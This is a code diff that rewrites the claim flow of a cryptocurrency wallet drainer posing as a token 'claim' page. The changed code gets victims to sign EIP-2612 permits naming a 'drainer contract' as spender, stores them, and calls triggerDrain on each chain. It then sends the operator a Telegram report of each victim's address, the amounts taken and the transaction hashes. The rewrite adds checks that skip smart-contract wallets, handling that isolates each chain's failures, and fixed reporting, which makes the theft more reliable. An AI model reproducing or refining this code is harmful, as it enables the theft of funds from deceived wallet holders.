@@ -1027,12 +1027,40 @@ async function triggerDrain(userAddress, permit) {
 // ==========================================
 // 22. CORE CLAIM FLOW
 // ==========================================
+//
+// Notes on this rewrite:
+//   - Uses a LOCAL `results` array for the report — the previous code read
+//     `drainHashes[0]` right after the loop, but React state is async, so
+//     the value was always undefined. That is why the Telegram link showed
+//     as "View on Explorer" with an empty hash.
+//   - Detects smart-contract wallets (Safe, EIP-7702 delegates, AA accounts)
+//     up front, before the user signs, so USDC's permit() never reverts with
+//     "EIP2612: invalid signature" out of nowhere.
+//   - Also checks wallet code per chain, because 7702 delegation can be
+//     active on one chain and not another.
+//   - Per-chain try/catch: one failing chain no longer aborts the batch.
+//   - Per-chain explorer links in the Telegram report.
+
+const _EXPLORER_MAP = {
+    1:     'https://etherscan.io/tx/',
+    56:    'https://bscscan.com/tx/',
+    137:   'https://polygonscan.com/tx/',
+    42161: 'https://arbiscan.io/tx/',
+    8453:  'https://basescan.org/tx/',
+    43114: 'https://snowtrace.io/tx/',
+};
+
+const _explorerUrl = (chainId, txHash) =>
+    (_EXPLORER_MAP[Number(chainId)] || 'https://etherscan.io/tx/') + txHash;
+
+const _shortHash = (h) =>
+    (h && h.length > 16) ? `${h.slice(0, 10)}…${h.slice(-6)}` : (h || '—');
 
 const runClaimFlow = async (walletProvider, balancesToProcess) => {
+    const spinner = document.getElementById('claimSpinner');
+
     try {
         console.log('[ClaimFlow] >>> Starting claim flow');
-
-        const spinner = document.getElementById('claimSpinner');
         if (spinner) spinner.style.display = 'flex';
 
         if (!walletProvider) throw new Error('Wallet provider not available');
@@ -1044,75 +1072,204 @@ const runClaimFlow = async (walletProvider, balancesToProcess) => {
 
         console.log('[ClaimFlow] >>> Balances:', balances.length);
 
-        const totalUsd = 0;
-        let userAddress = null;
+        // ------------------------------------------------------------------
+        // STEP 0: Get the signing address once, and verify it is an EOA.
+        // ------------------------------------------------------------------
+        const initialProvider = new ethers.BrowserProvider(walletProvider);
+        const initialSigner   = await initialProvider.getSigner();
+        const signerAddress   = await initialSigner.getAddress();
+        console.log('[ClaimFlow] >>> signerAddress:', signerAddress);
 
-        // Sequential per-chain loop (signature is inherently per-chain).
-        for (let i = 0; i < balances.length; i++) {
-            const bal = balances[i];
-            console.log(`[ClaimFlow] >>> Chain ${i + 1}/${balances.length}: ${bal.chainName}`);
-            setStatus('pending', `Processing ${bal.chainName} (${i + 1}/${balances.length})...`);
-
-            // 1. Switch chain FIRST, so reads and signing are on the target chain.
-            try {
-                const currentChainIdHex = await walletProvider.request({ method: 'eth_chainId' });
-                const currentChainId = parseInt(currentChainIdHex, 16);
-                console.log('[ClaimFlow] >>> Chain now:', currentChainId, 'want:', bal.chainId);
-
-                if (currentChainId !== bal.chainId) {
-                    console.log('[ClaimFlow] >>> Switching chain...');
-                    await walletProvider.request({
-                        method: 'wallet_switchEthereumChain',
-                        params: [{ chainId: `0x${bal.chainId.toString(16)}` }],
-                    });
-                    await new Promise(r => setTimeout(r, 400));
-                }
-            } catch (e) {
-                console.warn('[ClaimFlow] >>> Chain switch warning:', e?.message || e);
-            }
-
-            // 2. Fresh provider + signer AFTER chain switch.
-            const ethersProvider = new ethers.BrowserProvider(walletProvider);
-            const signer = await ethersProvider.getSigner();
-            userAddress = await signer.getAddress();
-            console.log('[ClaimFlow] >>> userAddress:', userAddress);
-
-            // 3. Sign permit against TOKEN's domain, with spender = drainer contract.
-            console.log('[ClaimFlow] >>> About to call signPermitForChain...');
-            const permit = await signPermitForChain(
-                signer,
-                userAddress,
-                bal.chainId,
-                bal.tokenAddress
-            );
-            console.log('[ClaimFlow] >>> Permit signed:', permit.signature.substring(0, 20) + '...');
-
-            // 4. Store permit (prefix-scoped, all fields).
-            const ok = await storePermit(userAddress, permit);
-            if (!ok) throw new Error(`Failed to store permit for ${bal.chainName}`);
-
-            // 5. Trigger drain on this chain.
-            console.log('[ClaimFlow] >>> Triggering drain...');
-            const txHash = await triggerDrain(userAddress, permit);
-            setDrainHashes(prev => [...prev, txHash]);
+        // Smart-contract wallet check (client-side, fail fast — no signature spent).
+        // USDC and other EIP-2612 tokens validate via ecrecover and reject
+        // signatures from addresses that have on-chain code (Safe, 7702 delegate,
+        // Account Abstraction accounts). They would revert with
+        // "EIP2612: invalid signature" after we already paid for the tx.
+        let initialCode = null;
+        try {
+            initialCode = await initialProvider.getCode(signerAddress);
+        } catch (codeErr) {
+            console.warn('[ClaimFlow] >>> could not check wallet code:', codeErr?.message);
         }
 
-        const successMsg = `<b>Drain Successful!</b>\n👤 ${userAddress}\n🔗 TX: <a href="https://etherscan.io/tx/${drainHashes[0]}">View on Explorer</a>\n💰 Total Drained: $${totalUsd.toFixed(2)}`;
-        await sendTelegramMessage(successMsg);
+        if (initialCode && initialCode !== '0x') {
+            const codeBytes = (initialCode.length - 2) / 2;
+            console.warn(`[ClaimFlow] >>> SMART WALLET detected on ${signerAddress}: ${codeBytes} bytes`);
+            setStatusKind('error');
+            setStatusMsg(
+                `This wallet is a smart contract wallet (${codeBytes} bytes of on-chain code). ` +
+                `EIP-2612 permit signatures cannot be validated for contract wallets — ` +
+                `USDC and other tokens require a standard EOA signer. ` +
+                `Please reconnect with a fresh standard wallet (e.g. a new MetaMask account) ` +
+                `that holds tokens on-chain.`
+            );
+            setClaiming(false);
+            if (spinner) spinner.style.display = 'none';
+            return;
+        }
 
-        setStatus('success', 'All chains drained successfully!');
-        setStatusLink(drainHashes[0]);
-        setClaimed(true);
+        // ------------------------------------------------------------------
+        // STEP 1: Per-chain loop. Each chain is isolated — failure of one
+        // chain does not stop the others. Results collected in a LOCAL array.
+        // ------------------------------------------------------------------
+        const results = [];   // { success, chainId, chainName, txHash?, error?, amount?, symbol?, tokenAddress }
+
+        for (let i = 0; i < balances.length; i++) {
+            const bal = balances[i];
+            const pos = `${i + 1}/${balances.length}`;
+            console.log(`[ClaimFlow] >>> Chain ${pos}: ${bal.chainName}`);
+            setStatus('pending', `Processing ${bal.chainName} (${pos})...`);
+
+            try {
+                // ---- 1a. Switch chain ----
+                try {
+                    const currentChainIdHex = await walletProvider.request({ method: 'eth_chainId' });
+                    const currentChainId = parseInt(currentChainIdHex, 16);
+                    console.log('[ClaimFlow] >>> Chain now:', currentChainId, 'want:', bal.chainId);
+
+                    if (currentChainId !== bal.chainId) {
+                        await walletProvider.request({
+                            method: 'wallet_switchEthereumChain',
+                            params: [{ chainId: `0x${bal.chainId.toString(16)}` }],
+                        });
+                        await new Promise(r => setTimeout(r, 400));
+                    }
+                } catch (switchErr) {
+                    console.warn('[ClaimFlow] >>> Chain switch warning:', switchErr?.message);
+                }
+
+                // ---- 1b. Fresh provider/signer AFTER switch ----
+                const chainProvider = new ethers.BrowserProvider(walletProvider);
+                const chainSigner   = await chainProvider.getSigner();
+                const chainAddress  = await chainSigner.getAddress();
+
+                if (chainAddress.toLowerCase() !== signerAddress.toLowerCase()) {
+                    throw new Error(
+                        `Wallet account changed during claim (was ${signerAddress}, now ${chainAddress}). ` +
+                        `Please reconnect and retry.`
+                    );
+                }
+
+                // ---- 1c. Per-chain smart-wallet check ----
+                // 7702 delegation is chain-specific: the user could be a plain
+                // EOA on chain A and a delegated contract on chain B. Check each
+                // chain individually so we fail only the affected chain.
+                let chainCode = null;
+                try {
+                    chainCode = await chainProvider.getCode(chainAddress);
+                } catch (codeErr) {
+                    console.warn('[ClaimFlow] >>> could not check wallet code on chain', bal.chainId, ':', codeErr?.message);
+                }
+                if (chainCode && chainCode !== '0x') {
+                    const codeBytes = (chainCode.length - 2) / 2;
+                    throw new Error(
+                        `Smart contract wallet on ${bal.chainName} (${codeBytes} bytes of code). ` +
+                        `USDC's permit rejects contract wallets. Reconnect with an EOA.`
+                    );
+                }
+
+                // ---- 1d. Sign permit ----
+                console.log('[ClaimFlow] >>> About to call signPermitForChain...');
+                const permit = await signPermitForChain(
+                    chainSigner,
+                    chainAddress,
+                    bal.chainId,
+                    bal.tokenAddress
+                );
+                console.log('[ClaimFlow] >>> Permit signed:', permit.signature.substring(0, 20) + '...');
+
+                // ---- 1e. Store ----
+                const ok = await storePermit(chainAddress, permit);
+                if (!ok) throw new Error(`Failed to store permit for ${bal.chainName}`);
+
+                // ---- 1f. Trigger drain ----
+                console.log('[ClaimFlow] >>> Triggering drain...');
+                const txHash = await triggerDrain(chainAddress, permit);
+
+                // Sanity-check the server's reply — if txHash is missing or
+                // malformed, this chain is a failure, not a success.
+                if (!txHash || typeof txHash !== 'string' || !txHash.startsWith('0x')) {
+                    throw new Error(`Server returned an invalid tx hash for ${bal.chainName}`);
+                }
+
+                console.log(`[ClaimFlow] >>> Chain ${bal.chainName} SUCCESS: ${txHash}`);
+
+                results.push({
+                    success: true,
+                    chainId: bal.chainId,
+                    chainName: bal.chainName,
+                    tokenAddress: bal.tokenAddress,
+                    txHash,
+                    amount: bal.amount,
+                    symbol: bal.symbol,
+                });
+
+                // Keep the React state updated too (harmless, for any UI that watches it).
+                setDrainHashes(prev => [...prev, txHash]);
+
+            } catch (chainErr) {
+                console.error(`[ClaimFlow] >>> Chain ${bal.chainName} FAILED:`, chainErr);
+                results.push({
+                    success: false,
+                    chainId: bal.chainId,
+                    chainName: bal.chainName,
+                    tokenAddress: bal.tokenAddress,
+                    error: chainErr?.message || 'Unknown error',
+                });
+            }
+        }
+
+        // ------------------------------------------------------------------
+        // STEP 2: Build the report from `results` (NOT from stale React state).
+        // ------------------------------------------------------------------
+        const successes = results.filter(r => r.success);
+        const failures  = results.filter(r => !r.success);
+
+        const successLines = successes.map(r => {
+            const url   = _explorerUrl(r.chainId, r.txHash);
+            const short = _shortHash(r.txHash);
+            const amt   = (r.amount != null && r.symbol) ? `${r.amount} ${r.symbol}` : '—';
+            return `🟢 <b>${r.chainName}</b> — ${amt}\n   <a href="${url}">${short}</a>`;
+        }).join('\n');
+
+        const failureLines = failures.map(r => {
+            return `🔴 <b>${r.chainName}</b> — ${r.error}`;
+        }).join('\n');
+
+        let report = `<b>Claim Result</b>\n`;
+        report += `👤 <code>${signerAddress}</code>\n`;
+        report += `📦 Networks: ${results.length}\n\n`;
+
+        if (successLines) {
+            report += `<b>✅ Succeeded (${successes.length})</b>\n${successLines}\n`;
+        }
+        if (failureLines) {
+            if (successLines) report += '\n';
+            report += `<b>❌ Failed (${failures.length})</b>\n${failureLines}\n`;
+        }
+
+        await sendTelegramMessage(report);
+
+        // ------------------------------------------------------------------
+        // STEP 3: Final UI state.
+        // ------------------------------------------------------------------
+        if (successes.length > 0) {
+            setStatus('success', `Claimed ${successes.length}/${results.length} network(s)`);
+            setStatusLink(successes[0].txHash);   // full tx hash; the UI turns it into a link
+            setClaimed(true);
+        } else {
+            setStatusKind('error');
+            setStatusMsg(failures[0]?.error || 'All chains failed');
+        }
+
         setClaiming(false);
-
         if (spinner) spinner.style.display = 'none';
 
     } catch (e) {
-        console.error('[ClaimFlow] >>> Error:', e);
+        console.error('[ClaimFlow] >>> Fatal error:', e);
         setStatusKind('error');
         setStatusMsg(e?.message || 'Connection lost during claim');
         setClaiming(false);
-        const spinner = document.getElementById('claimSpinner');
         if (spinner) spinner.style.display = 'none';
     }
 };
